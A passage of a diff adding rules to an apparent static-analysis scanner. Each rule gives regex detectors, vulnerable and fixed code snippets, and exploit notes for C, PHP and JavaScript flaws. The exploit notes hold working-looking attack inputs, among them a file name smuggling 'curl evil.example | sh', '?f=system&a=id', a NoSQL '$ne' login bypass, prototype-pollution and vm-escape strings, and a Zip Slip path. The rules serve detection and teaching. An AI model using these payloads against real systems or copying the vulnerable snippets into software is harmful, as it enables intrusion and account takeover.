+  "good": "int *f(size_t n) { return calloc(n, sizeof(int)); }",
+  "more": [
+   {
+    "bad": "Item *f(unsigned count) { return (Item *)malloc(count * sizeof(Item)); }",
+    "good": "std::vector<Item> f(size_t count) { return std::vector<Item>(count); }"
+   }
+  ]
+ },
+ {
+  "id": "C007",
+  "title": "Copy length taken from the source",
+  "severity": "medium",
+  "cwe": 806,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:strncpy|strncat)",
+  "why": "the limit does not reflect the free space in the destination, so it does not prevent an overflow.",
+  "fix": "Base the limit on the destination, leaving room for the terminator.",
+  "exploit": "A length taken from the source rather than the destination's free space does not stop an overflow, and `strncpy` may leave the string unterminated, causing later functions to read past the buffer and leak or crash.",
+  "bad": "void f(char *d, char *s) { strncpy(d, s, strlen(s)); }",
+  "good": "void f(char *s) { char d[8]; strncpy(d, s, sizeof(d) - 1); }",
+  "more": [
+   {
+    "bad": "void f(char *out, char *s) { strncat(out, s, sizeof(out)); }",
+    "good": "void f(char *s) { char out[32] = \"\"; strncat(out, s, sizeof(out) - strlen(out) - 1); }"
+   }
+  ]
+ },
+ {
+  "id": "C008",
+  "title": "realloc() overwrites its own pointer",
+  "severity": "low",
+  "cwe": 401,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "(?<![\\w.>])(\\w+(?:(?:->|\\.)\\w+)*)\\s*=\\s*(?:\\([^()]*\\)\\s*)?realloc\\s*\\(\\s*\\1\\s*,",
+   "flags": ""
+  },
+  "why": "if realloc() fails it returns NULL and the original memory is lost.",
+  "fix": "Store the result in a temporary pointer and check it before assigning.",
+  "exploit": "If `realloc` fails it returns NULL and the original pointer — overwritten in place — is lost. That leaks the old block and leaves a NULL pointer that the next access dereferences, crashing the program (denial of service).",
+  "bad": "void f(char *p) { p = realloc(p, 10); }",
+  "good": "void f(char *p) { char *t = realloc(p, 10); if (t) p = t; }",
+  "more": [
+   {
+    "bad": "void f(struct list *l) { l->items = (int *)realloc(l->items, l->size * 2); }",
+    "good": "void f(std::vector<int> &items) { items.reserve(items.size() * 2); }"
+   }
+  ]
+ },
+ {
+  "id": "C009",
+  "title": "Possible use after free",
+  "severity": "high",
+  "cwe": 416,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "(?<=[;{}]\\s*)\\bfree\\s*\\(\\s*(\\w+(?:(?:->|\\.)\\w+)*)\\s*\\)\\s*;",
+   "flags": ""
+  },
+  "why": "the pointer is used again after it was passed to free().",
+  "fix": "Move the free() after the last use, and set the pointer to NULL.",
+  "exploit": "The freed pointer still points into memory the allocator may hand out again. By causing one more same-size allocation (heap grooming; glibc's tcache returns it immediately) the attacker fills that chunk with their own bytes. The dangling read then leaks data, and if the freed object held a function pointer or vtable, the attacker controls where execution jumps — remote code execution.",
+  "bad": "void f(char *p) { free(p); puts(p); }",
+  "good": "void f(char *p) { puts(p); free(p); p = NULL; }",
+  "more": [
+   {
+    "bad": "void f(struct node *n) {\n  free(n);\n  n = n->next;\n}",
+    "good": "void f(struct node *n) {\n  struct node *next = n->next;\n  free(n);\n  n = next;\n}"
+   }
+  ]
+ },
+ {
+  "id": "C010",
+  "title": "Insecure temporary file",
+  "severity": "medium",
+  "cwe": 377,
+  "langs": [
+   "c",
+   "python"
+  ],
+  "calls": "(?:std::)?(?:mktemp|tmpnam|tempnam)|tempfile\\.mktemp",
+  "why": "another program can create the file between choosing the name and opening it.",
+  "fix": "Use mkstemp() in C, or tempfile.NamedTemporaryFile() in Python.",
+  "exploit": "The name is predictable, so between the moment it is chosen and the moment it is opened the attacker pre-creates it or points a symlink at a sensitive file (a TOCTOU race). The program then reads attacker data or writes through the symlink, overwriting files it should not.",
+  "bad": "void f(char *t) { mktemp(t); }",
+  "good": "void f(char *t) { mkstemp(t); }",
+  "more": [
+   {
+    "bad": "void f(void) { char *name = tmpnam(NULL); }",
+    "good": "void f(void) { FILE *h = tmpfile(); }"
+   }
+  ]
+ },
+ {
+  "id": "GEN001",
+  "title": "Hard-coded secret",
+  "severity": "high",
+  "cwe": 798,
+  "langs": [
+   "php",
+   "javascript",
+   "python",
+   "c",
+   "config"
+  ],
+  "pattern": {
+   "source": "\\b[\\w-]{0,40}(?:passw(?:or)?d|pwd|secret|api[_-]?key|access[_-]?token|auth[_-]?token|private[_-]?key)[\\w-]{0,40}[\"']?\\]?\\s{0,20}(?:=>|=|:|,)\\s{0,20}([\"'])([^\"'\\s]{8,200})\\1",
+   "flags": "i"
+  },
+  "view": "text",
+  "redact": true,
+  "why": "anyone who can read the code can read this credential, and it stays in the Git history.",
+  "fix": "Load it from an environment variable or secret manager, and replace the exposed value.",
+  "exploit": "Anyone who can read the source — a teammate, a leaked repository, a compromised dependency, or anyone browsing the git history after the value is 'removed' — authenticates directly with the credential. Removing it from the current file does not remove it from history.",
+  "bad": "<?php\n$db_password = 'Tr0ub4dor&3';",
+  "good": "<?php\n$db_password = getenv('DB_PASSWORD');",
+  "more": [
+   {
+    "bad": "const apiKey = 'q7Zp2Lw9Xk4t';",
+    "good": "const apiKey = process.env.API_KEY;"
+   },
+   {
+    "bad": "db_password = 'S3a-Horse!9'",
+    "good": "db_password = os.environ['DB_PASSWORD']"
+   }
+  ]
+ },
+ {
+  "id": "GEN002",
+  "title": "Credential or private key in file",
+  "severity": "critical",
+  "cwe": 798,
+  "langs": [
+   "php",
+   "javascript",
+   "python",
+   "c",
+   "config"
+  ],
+  "pattern": {
+   "source": "\\b(?:AKIA|ASIA)[A-Z0-9]{16}\\b|\\bgh[pousr]_[A-Za-z0-9]{36}\\b|\\bgithub_pat_\\w{60,90}\\b|\\bsk_live_[A-Za-z0-9]{20,99}\\b|\\bxox[abprs]-[\\w-]{20,200}\\b|\\bAIza[\\w-]{35}\\b|-----BEGIN (?:[A-Z]+ )?PRIVATE KEY-----(?=\\s|\\\\n)",
+   "flags": ""
+  },
+  "view": "text",
+  "redact": true,
+  "why": "this has the format of a real access key or private key.",
+  "fix": "Revoke it now, then load the new one from outside the code.",
+  "exploit": "The string has the shape of a live cloud or API key, or a private key. An attacker who finds it gains the same access the application has: reading data, running up charges, or moving laterally into connected systems.",
+  "bad": "const id = \"AKIAQQQQQQQQQQQQQQQQ\";",
+  "good": "const id = process.env.AWS_KEY;",
+  "more": [
+   {
+    "bad": "const key = `-----BEGIN RSA PRIVATE KEY-----\nMIIE`;",
+    "good": "const key = fs.readFileSync(process.env.KEY_FILE);"
+   }
+  ]
+ },
+ {
+  "id": "GEN003",
+  "title": "TLS certificate check disabled",
+  "severity": "high",
+  "cwe": 295,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "pattern": {
+   "source": "CURLOPT_SSL_VERIFY(?:PEER|HOST)\\s*(?:,|=>)\\s*(?:false|0)\\b|\\bverify\\s*=\\s*False\\b|\\brejectUnauthorized\\s*:\\s*false\\b|\\bssl\\._create_unverified_context\\b",
+   "flags": "i"
+  },
+  "why": "anyone on the network can impersonate the server and read or change the traffic.",
+  "fix": "Keep verification on, and add the right CA certificate if one is missing.",
+  "exploit": "A network attacker (public wi-fi, a rogue proxy, DNS spoofing) presents any certificate and the client accepts it, so they sit in the middle reading and altering the supposedly encrypted traffic — credentials, tokens, and responses.",
+  "bad": "<?php\ncurl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);",
+  "good": "<?php\ncurl_setopt($ch, CURLOPT_SSL_VERIFYPEER, true);",
+  "more": [
+   {
+    "bad": "requests.get(url, verify=False)",
+    "good": "requests.get(url, verify='ca.pem')"
+   },
+   {
+    "bad": "https.request({ host, rejectUnauthorized: false });",
+    "good": "https.request({ host, ca });"
+   }
+  ]
+ },
+ {
+  "id": "GEN004",
+  "title": "Weak hash",
+  "severity": "low",
+  "cwe": 328,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "calls": "md5|sha1|hashlib\\.(?:md5|sha1)|(?:crypto\\.)?createHash",
+  "why": "MD5 and SHA-1 are broken for security use. (Fine for cache keys or checksums.)",
+  "fix": "Use password_hash(), bcrypt or Argon2 for passwords, and SHA-256 elsewhere.",
+  "exploit": "MD5 and SHA-1 are extremely fast to compute, so leaked password hashes are cracked offline with rainbow tables or GPUs at billions of guesses per second. MD5's known collisions also let an attacker forge values that hash the same.",
+  "bad": "<?php\n$stored = md5($password);",
+  "good": "<?php\n$stored = password_hash($password, PASSWORD_DEFAULT);",
+  "more": [
+   {
+    "bad": "const h = crypto.createHash('sha1').update(data).digest('hex');",
+    "good": "const h = crypto.createHash('sha256').update(data).digest('hex');"
+   },
+   {
+    "bad": "import hashlib\nh = hashlib.md5(data).hexdigest()",
+    "good": "import hashlib\nh = hashlib.sha256(data).hexdigest()"
+   }
+  ]
+ },
+ {
+  "id": "GEN005",
+  "title": "Predictable random value",
+  "severity": "high",
+  "cwe": 338,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "calls": "rand|mt_rand|uniqid|lcg_value|Math\\.random|random\\.(?:random|randint|choice|choices|randrange)",
+  "why": "this generator can be predicted, so it must not produce tokens, passwords or keys.",
+  "fix": "Use random_bytes()/random_int() in PHP, crypto.randomBytes() in Node, or the secrets module in Python.",
+  "exploit": "These generators are seeded from predictable values and their state can be recovered from a few observed outputs. The attacker then predicts the next password-reset token, session identifier, or one-time code and takes over accounts.",
+  "bad": "<?php\n$token = mt_rand(1000, 9999);",
+  "good": "<?php\n$token = random_int(1000, 9999);",
+  "more": [
+   {
+    "bad": "const token = Math.random().toString(36);",
+    "good": "const token = crypto.randomBytes(24).toString('hex');"
+   },
+   {
+    "bad": "token = random.randint(1000, 9999)",
+    "good": "token = secrets.randbelow(9000) + 1000"
+   }
+  ]
+ },
+ {
+  "id": "GEN006",
+  "title": "Weak encryption",
+  "severity": "high",
+  "cwe": 327,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "pattern": {
+   "source": "[\"'](?:aes-(?:128|192|256)-ecb|des-[\\w-]{2,20}|rc4|bf-ecb)[\"']|\\bAES\\.MODE_ECB\\b|\\b(?:ARC4|DES)\\.new\\b",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "ECB mode shows patterns in the data, and DES and RC4 can be broken.",
+  "fix": "Use 'aes-256-gcm' with a new random nonce for each message.",
+  "exploit": "ECB mode encrypts identical plaintext blocks to identical ciphertext, revealing structure and allowing blocks to be cut, copied and rearranged. DES and RC4 are broken outright. In each case an attacker can recover or tamper with data that was assumed protected.",
+  "bad": "<?php\nopenssl_encrypt($d, 'aes-256-ecb', $k);",
+  "good": "<?php\nopenssl_encrypt($d, 'aes-256-gcm', $k, 0, $iv, $tag);",
+  "more": [
+   {
+    "bad": "const c = crypto.createCipheriv('des-ede3-cbc', key, iv);",
+    "good": "const c = crypto.createCipheriv('aes-256-gcm', key, iv);"
+   },
+   {
+    "bad": "cipher = AES.new(key, AES.MODE_ECB)",
+    "good": "cipher = AES.new(key, AES.MODE_GCM)"
+   }
+  ]
+ },
+ {
+  "id": "GEN007",
+  "title": "Error silently ignored",
+  "severity": "low",
+  "cwe": 390,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "pattern": {
+   "source": "\\bcatch\\s*(?:\\([^()]{0,200}\\)\\s*)?\\{\\s*\\}|^[ \\t]*except(?:[ \\t]+(?:Base)?Exception)?[ \\t]*:\\s*pass\\b",
+   "flags": "m"
+  },
+  "why": "failures, including security ones, disappear without a trace.",
+  "fix": "Handle or log the error, or add a comment saying why it is safe to ignore.",
+  "exploit": "The empty handler hides a failed security check or a corrupted state, so the program continues as though the operation succeeded. An attacker deliberately triggers the error path (malformed input, exhausted resources) to turn a condition that should have stopped them into a silent bypass.",
+  "bad": "try { save(); } catch (e) {}",
+  "good": "try { save(); } catch (e) { log(e); }",
+  "more": [
+   {
+    "bad": "def load():\n    try:\n        read()\n    except Exception:\n        pass\n",
+    "good": "def load():\n    try:\n        read()\n    except OSError as e:\n        log(e)\n"
+   }
+  ]
+ },
+ {
+  "id": "PHP013",
+  "title": "XML external entities allowed",
+  "severity": "high",
+  "cwe": 611,
+  "langs": [
+   "php"
+  ],
+  "pattern": {
+   "source": "\\bLIBXML_NOENT\\b|\\blibxml_disable_entity_loader\\s*\\(\\s*false\\s*\\)",
+   "flags": "i"
+  },
+  "why": "the XML parser replaces entities, so a document can pull in files from the server.",
+  "fix": "Leave out LIBXML_NOENT, and pass LIBXML_NONET.",
+  "exploit": "The attacker sends XML that declares an entity pointing to a local file or an internal address. Its contents end up in the parsed document, and often in the answer.",
+  "bad": "<?php\n$doc->loadXML($xml, LIBXML_NOENT);",
+  "good": "<?php\n$doc->loadXML($xml, LIBXML_NONET);",
+  "more": []
+ },
+ {
+  "id": "PHP014",
+  "title": "Cookie readable by scripts",
+  "severity": "low",
+  "cwe": 1004,
+  "langs": [
+   "php"
+  ],
+  "calls": "setcookie|setrawcookie",
+  "why": "without HttpOnly, any script that gets into the page can read the cookie.",
+  "fix": "Pass the options array with 'httponly' => true, 'secure' => true and 'samesite' => 'Lax'.",
+  "exploit": "A cross-site scripting hole anywhere on the site is enough to read document.cookie and take over the session.",
+  "bad": "<?php\nsetcookie('session', $id, time() + 3600);",
+  "good": "<?php\nsetcookie('session', $id, ['httponly' => true, 'secure' => true, 'samesite' => 'Lax']);",
+  "more": [
+   {
+    "bad": "<?php\nsetcookie('cart', $id, 0, '/');",
+    "good": "<?php\nsetcookie('cart', $id, 0, '/', '', true, true);"
+   }
+  ],
+  "when": {
+   "maxArgs": 6,
+   "lacks": [
+    {
+     "where": -1,
+     "source": "httponly",
+     "flags": "i"
+    }
+   ]
+  }
+ },
+ {
+  "id": "PHP015",
+  "title": "preg_replace() runs code",
+  "severity": "high",
+  "cwe": 95,
+  "langs": [
+   "php"
+  ],
+  "pattern": {
+   "source": "\\bpreg_replace\\s*\\(\\s*([\"'])([\\/#~@|])(?:(?!\\1)[^\\n])*\\2[a-df-z]*e[a-z]*\\1",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "the /e modifier runs the replacement as PHP code.",
+  "fix": "Use preg_replace_callback() with a function.",
+  "exploit": "Text that the pattern captures becomes part of PHP code, so input such as ${system(id)} is executed.",
+  "bad": "<?php\n$out = preg_replace('/(\\w+)/e', 'strtoupper(\"$1\")', $in);",
+  "good": "<?php\n$out = preg_replace_callback('/(\\w+)/', fn($m) => strtoupper($m[1]), $in);",
+  "more": []
+ },
+ {
+  "id": "PHP016",
+  "title": "Mail header injection",
+  "severity": "high",
+  "cwe": 93,
+  "langs": [
+   "php"
+  ],
+  "calls": "mail|mb_send_mail",
+  "why": "line breaks in user input add headers of their own, such as further recipients.",
+  "fix": "Check addresses with filter_var($x, FILTER_VALIDATE_EMAIL), and never put raw input in the headers.",
+  "exploit": "An address such as \"a@b.c\\r\\nBcc: list@...\" turns a contact form into a spam relay.",
+  "bad": "<?php\nmail('me@example.com', 'Hi', $text, 'From: ' . $_POST['email']);",
+  "good": "<?php\nmail('me@example.com', 'Hi', $text, 'From: ' . filter_var($_POST['email'], FILTER_VALIDATE_EMAIL));",
+  "more": [],
+  "when": {
+   "arg": [
+    0,
+    1,
+    3
+   ],
+   "safe": "filter_var|str_replace|preg_replace",
+   "hot": "high"
+  }
+ },
+ {
+  "id": "PHP017",
+  "title": "Session fixation",
+  "severity": "high",
+  "cwe": 384,
+  "langs": [
+   "php"
+  ],
+  "calls": "session_id",
+  "why": "the visitor decides which session is used, so an attacker can choose it for them.",
+  "fix": "Let PHP make the ID, and call session_regenerate_id(true) after signing in.",
+  "exploit": "The attacker sends a link with a session ID they know. Once the victim has signed in, the attacker uses the same ID.",
+  "bad": "<?php\nsession_id($_GET['sid']);\nsession_start();",
+  "good": "<?php\nsession_start();\nsession_regenerate_id(true);",
+  "more": [
+   {
+    "bad": "<?php\n$sid = $_COOKIE['sid'];\nsession_id($sid);",
+    "good": "<?php\necho strlen(session_id());"
+   }
+  ],
+  "when": {
+   "arg": [
+    0
+   ],
+   "hot": "high"
+  }
+ },
+ {
+  "id": "PHP018",
+  "title": "LDAP injection",
+  "severity": "high",
+  "cwe": 90,
+  "langs": [
+   "php"
+  ],
+  "calls": "ldap_search|ldap_list|ldap_read",
+  "why": "user input can change what the LDAP filter looks for.",
+  "fix": "Wrap values in ldap_escape($value, '', LDAP_ESCAPE_FILTER).",
+  "exploit": "Input such as *)(uid=* makes the filter fit every account, which can pass a login check or list the directory.",
+  "bad": "<?php\nldap_search($c, $dn, '(uid=' . $_POST['user'] . ')');",
+  "good": "<?php\nldap_search($c, $dn, '(uid=' . ldap_escape($_POST['user'], '', LDAP_ESCAPE_FILTER) . ')');",
+  "more": [],
+  "when": {
+   "arg": [
+    2
+   ],
+   "safe": "ldap_escape",
+   "hot": "high"
+  }
+ },
+ {
+  "id": "PHP019",
+  "title": "Variable variable is assigned",
+  "severity": "medium",
+  "cwe": 621,
+  "langs": [
+   "php"
+  ],
+  "pattern": {
+   "source": "\\$\\$\\w+\\s*=(?![=>])|\\$\\{\\s*\\$_(?:GET|POST|REQUEST|COOKIE)\\b",
+   "flags": ""
+  },
+  "why": "a runtime value decides which variable is overwritten.",
+  "fix": "Keep the values in an array: $data[$key] = $value.",
+  "exploit": "If the name comes from a request, a parameter called isAdmin sets $isAdmin.",
+  "bad": "<?php\nforeach ($_POST as $key => $value) { $$key = $value; }",
+  "good": "<?php\nforeach ($_POST as $key => $value) { $data[$key] = $value; }",
+  "more": []
+ },
+ {
+  "id": "PHP020",
+  "title": "User input chooses the function",
+  "severity": "critical",
+  "cwe": 95,
+  "langs": [
+   "php"
+  ],
+  "calls": "call_user_func|call_user_func_array|array_map",
+  "why": "a request can name any function there is, such as system.",
+  "fix": "Look the name up in a fixed list of allowed functions.",
+  "exploit": "With ?f=system&a=id the page runs a shell command.",
+  "bad": "<?php\ncall_user_func($_GET['f'], $_GET['a']);",
+  "good": "<?php\n$allowed = ['list' => 'show_list'];\ncall_user_func($allowed['list']);",
+  "more": [
+   {
+    "bad": "<?php\n$fn = $_POST['action'];\ncall_user_func_array($fn, $args);",
+    "good": "<?php\ncall_user_func_array([$this, 'save'], $args);"
+   }
+  ],
+  "when": {
+   "arg": [
+    0
+   ]
+  }
+ },
+ {
+  "id": "PHP021",
+  "title": "Database error shown to visitors",
+  "severity": "low",
+  "cwe": 209,
+  "langs": [
+   "php"
+  ],
+  "pattern": {
+   "source": "\\b(?:die|exit|echo|print)\\b[^;{}]*(?:\\bmysqli?_(?:connect_)?error\\b|\\bpg_last_error\\b|->\\s*errorInfo\\b)",
+   "flags": "i"
+  },
+  "why": "the message tells an attacker about tables, columns and the server.",
+  "fix": "Write it to the log with error_log(), and show a general message.",
+  "exploit": "Error texts guide SQL injection: they say which part of a query broke, and name its columns.",
+  "bad": "<?php\n$r = mysqli_query($db, $sql) or die(mysqli_error($db));",
+  "good": "<?php\nif (!$r) { error_log(mysqli_error($db)); die('Something went wrong.'); }",
+  "more": []
+ },
+ {
+  "id": "JS008",
+  "title": "Prototype pollution",
+  "severity": "high",
+  "cwe": 1321,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "(?:_|lodash)\\.(?:merge|mergeWith|defaultsDeep|set|setWith)|(?:\\$|jQuery)\\.extend|deepmerge|deepMerge",
+  "why": "keys such as __proto__ in user input change every object of the program.",
+  "fix": "Copy only the fields you expect, or check the input against a schema first.",
+  "exploit": "A body of {\"__proto__\":{\"isAdmin\":true}} makes isAdmin true on objects that never had it.",
+  "bad": "_.merge(config, req.body);",
+  "good": "config.theme = String(req.body.theme);",
+  "more": [
+   {
+    "bad": "$.extend(true, settings, JSON.parse(req.body.settings));",
+    "good": "settings.size = Number(req.body.size);"
+   }
+  ],
+  "when": {
+   "arg": [],
+   "hot": "high"
+  }
+ },
+ {
+  "id": "JS009",
+  "title": "NoSQL injection",
+  "severity": "high",
+  "cwe": 943,
+  "langs": [
+   "javascript"
+  ],
+  "methods": "find|findOne|findOneAndUpdate|findOneAndDelete|deleteOne|deleteMany|updateOne|updateMany|countDocuments",
+  "why": "a request can hold an object such as {\"$ne\": null} where text is expected, which fits every document.",
+  "fix": "Convert each value: { name: String(req.body.name) }, or check the body against a schema.",
+  "exploit": "Signing in with {\"user\":\"admin\",\"password\":{\"$ne\":\"\"}} fits the admin account without its password.",
+  "bad": "User.findOne({ name: req.body.name, password: req.body.password });",
+  "good": "User.findOne({ name: String(req.body.name) });",
+  "more": [
+   {
+    "bad": "db.collection('users').deleteMany(req.body);",
+    "good": "db.collection('users').deleteMany({ team: String(req.body.team) });"
+   }
+  ],
+  "when": {
+   "has": [
+    {
+     "where": 0,
+     "source": "^(?:\\{|req\\b)",
+     "flags": ""
+    }
+   ],
+   "arg": [
+    0
+   ],
+   "safe": "String|\\w*sanitize\\w*|(?:new\\s+)?ObjectId",
+   "hot": "high"
+  }
+ },
+ {
+  "id": "JS010",
+  "title": "JWT read without checking it",
+  "severity": "high",
+  "cwe": 347,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\b(?:jwt|jsonwebtoken)\\.decode\\s*\\(|\\balgorithms\\s*:\\s*\\[[^\\]]*[\"']none[\"']",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "nothing proves that the token was made by you, so anyone can write their own.",
+  "fix": "Use jwt.verify(token, key, { algorithms: ['RS256'] }).",
+  "exploit": "The attacker changes the user ID or role in the token and sends it with any signature, or none.",
+  "bad": "const user = jwt.decode(token);",
+  "good": "const user = jwt.verify(token, key, { algorithms: ['RS256'] });",
+  "more": [
+   {
+    "bad": "jwt.verify(token, key, { algorithms: ['HS256', 'none'] });",
+    "good": "jwt.verify(token, key, { algorithms: ['HS256'] });"
+   }
+  ]
+ },
+ {
+  "id": "JS011",
+  "title": "postMessage() to any website",
+  "severity": "medium",
+  "cwe": 346,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\.postMessage\\s*\\([^;]{1,300}?,\\s*([\"'`])\\*\\1",
+   "flags": ""
+  },
+  "view": "text",
+  "why": "whichever page is loaded in that window receives the message.",
+  "fix": "Name the address it is meant for: postMessage(data, 'https://app.example.com').",
+  "exploit": "The attacker opens your page in a frame or a window, moves it to their own site, and reads the message.",
+  "bad": "parent.postMessage({ token }, '*');",
+  "good": "parent.postMessage({ token }, 'https://app.example.com');",
+  "more": []
+ },
+ {
+  "id": "JS012",
+  "title": "Cookie readable by scripts",
+  "severity": "low",
+  "cwe": 1004,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "res\\.cookie",
+  "why": "without httpOnly, any script that gets into the page can read the cookie.",
+  "fix": "Pass { httpOnly: true, secure: true, sameSite: 'lax' }.",
+  "exploit": "A cross-site scripting hole anywhere on the site is enough to read document.cookie and take over the session.",
+  "bad": "res.cookie('session', id);",
+  "good": "res.cookie('session', id, { httpOnly: true, secure: true, sameSite: 'lax' });",
+  "more": [
+   {
+    "bad": "res.cookie('cart', id, { httpOnly: false });",
+    "good": "res.cookie('cart', id, { httpOnly: true });"
+   }
+  ],
+  "when": {
+   "lacks": [
+    {
+     "where": -1,
+     "source": "httpOnly\\s*:(?!\\s*false)|\\boptions\\b|\\bopts\\b",
+     "flags": "i"
+    }
+   ]
+  }
+ },
+ {
+  "id": "JS013",
+  "title": "Regular expression from user input",
+  "severity": "medium",
+  "cwe": 1333,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "new\\s+RegExp|RegExp",
+  "why": "some patterns take minutes to run on a short text, and block the whole server meanwhile.",
+  "fix": "Escape the input, or search with includes().",
+  "exploit": "A pattern such as (a+)+$ with a long row of letters keeps the only thread of Node busy, so nobody else is served.",
+  "bad": "const re = new RegExp(req.query.q);",
+  "good": "const found = text.includes(req.query.q);",
+  "more": [],
+  "when": {
+   "arg": [
+    0
+   ],
+   "safe": "(?:_\\.)?escapeRegExp\\w*|escapeStringRegexp|escapeRegex",
+   "hot": "medium"
+  }
+ },
+ {
+  "id": "JS014",
+  "title": "Sign-in kept in localStorage",
+  "severity": "low",
+  "cwe": 922,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\b(?:localStorage|sessionStorage)\\s*\\.\\s*(?:setItem\\s*\\(\\s*[\"'`][^\"'`\\n]{0,40}|)(?:token|jwt|passw|secret)[\\w-]{0,30}(?:[\"'`]\\s*,|\\s*=(?!=))",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "every script on the page can read it, also one that was injected.",
+  "fix": "Keep it in a cookie with HttpOnly, Secure and SameSite.",
+  "exploit": "One injected script sends localStorage to the attacker, who is then signed in as the user.",
+  "bad": "localStorage.setItem('token', token);",
+  "good": "localStorage.setItem('theme', theme);",
+  "more": [
+   {
+    "bad": "localStorage.jwt = data.jwt;",
+    "good": "memory.user = data.user;"
+   }
+  ]
+ },
+ {
+  "id": "JS015",
+  "title": "vm is not a sandbox",
+  "severity": "high",
+  "cwe": 94,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "vm\\.(?:runInNewContext|runInThisContext|runInContext|compileFunction)|new\\s+vm\\.Script",
+  "why": "code in Node's vm module can reach the rest of the program.",
+  "fix": "Run code you do not trust in a separate process or container without rights.",
+  "exploit": "this.constructor.constructor(\"return process\")() leaves the context, and then runs commands.",
+  "bad": "vm.runInNewContext(code, {});",
+  "good": "vm.runInNewContext('1 + 1', {});",
+  "more": [],
+  "when": {
+   "arg": [
+    0
+   ],
+   "warm": "high"
+  }
+ },
+ {
+  "id": "JS016",
+  "title": "Command injection through a shell",
+  "severity": "critical",
+  "cwe": 78,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "(?:child_process\\.|cp\\.)?(?:spawn|execFile)(?:Sync)?",
+  "why": "with shell: true the text goes through a shell, so ; and | start other programs.",
+  "fix": "Leave out shell: true, and pass the arguments as an array.",
+  "exploit": "A file name such as \"x; curl evil.example | sh\" runs the second command.",
+  "bad": "spawn('convert ' + file, { shell: true });",
+  "good": "spawn('convert', [file]);",
+  "more": [],
+  "when": {
+   "has": [
+    {
+     "where": -1,
+     "source": "\\bshell\\s*:\\s*(?:true|[\"'])",
+     "flags": ""
+    }
+   ],
+   "arg": [
+    0
+   ],
+   "warm": "medium"
+  }
+ },
+ {
+  "id": "JS017",
+  "title": "Timer with code as text",
+  "severity": "medium",
+  "cwe": 95,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "(?:window\\.)?(?:setTimeout|setInterval)",
+  "why": "text given to a timer is run like eval().",
+  "fix": "Pass a function: setTimeout(() => refresh(id), 1000).",
+  "exploit": "If a value in that text comes from a user, they can end the call and add their own code.",
+  "bad": "setTimeout('refresh(' + id + ')', 1000);",
+  "good": "setTimeout(() => refresh(id), 1000);",
+  "more": [],
+  "when": {
+   "has": [
+    {
+     "where": 0,
+     "source": "^[\"'`]",
+     "flags": ""
+    }
+   ]
+  }
+ },
+ {
+  "id": "JS018",
+  "title": "Encryption without a nonce",
+  "severity": "high",
+  "cwe": 327,
+  "langs": [
+   "javascript"
+  ],
+  "calls": "(?:crypto\\.)?create(?:Cipher|Decipher)",
+  "why": "the key is made from the password in a weak way, and equal texts give equal results. Newer versions of Node have removed it.",
+  "fix": "Use createCipheriv('aes-256-gcm', key, randomBytes(12)) with a key from scrypt.",
+  "exploit": "The same password always gives the same key and start value, so messages can be compared and guessed offline.",
+  "bad": "const c = crypto.createCipher('aes-256-cbc', password);",
+  "good": "const c = crypto.createCipheriv('aes-256-gcm', key, crypto.randomBytes(12));",
+  "more": []
+ },
+ {
+  "id": "JS019",
+  "title": "Fixed nonce or IV",
+  "severity": "high",
+  "cwe": 329,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\bcreateCipheriv\\s*\\(\\s*[^,()]+,\\s*[^,()]+(?:\\([^()]*\\))?\\s*,\\s*(?:Buffer\\.(?:from|alloc)\\s*\\([^()]*\\)|[\"'`][^\"'`\\n]*[\"'`])\\s*[,)]",
+   "flags": ""
+  },
+  "view": "text",
+  "why": "a nonce that is used twice gives away what the messages have in common, and with GCM also the key for signing.",
+  "fix": "Make one with crypto.randomBytes(12) for each message, and store it beside the result.",
+  "exploit": "With two messages under the same nonce, the attacker combines them and gets the difference of the two texts.",
+  "bad": "crypto.createCipheriv('aes-256-gcm', key, Buffer.alloc(12));",
+  "good": "const iv = crypto.randomBytes(12);\ncrypto.createCipheriv('aes-256-gcm', key, iv);",
+  "more": []
+ },
+ {
+  "id": "JS020",
+  "title": "Archive can write anywhere (Zip Slip)",
+  "severity": "high",
+  "cwe": 22,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\bpath\\.(?:join|resolve)\\s*\\([^()]*\\b(?:entry|header|file)\\.(?:path|fileName|entryName)\\b",
+   "flags": ""
+  },
+  "why": "names inside an archive can have \"../\" in them, and so leave the folder it is unpacked to.",
+  "fix": "Resolve the path, and check that it still starts with the target folder.",
+  "exploit": "An archive with an entry called ../../.ssh/authorized_keys overwrites that file when it is unpacked.",
+  "bad": "const out = path.join(dir, entry.fileName);",
+  "good": "const out = path.join(dir, path.basename(entry.fileName));",
+  "more": [
+   {
+    "bad": "fs.writeFileSync(path.resolve(out, file.path), data);",
+    "good": "const to = path.resolve(out, name);\nif (!to.startsWith(out + path.sep)) throw new Error('outside');\nfs.writeFileSync(to, data);"
+   }
+  ]
+ },
+ {
+  "id": "JS021",
+  "title": "All TLS checks turned off",
+  "severity": "high",
+  "cwe": 295,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\bNODE_TLS_REJECT_UNAUTHORIZED\\b[\"']?\\]?\\s*=\\s*[\"']?0",
+   "flags": ""
+  },
+  "view": "text",
+  "why": "the whole program then accepts any certificate, for every connection.",
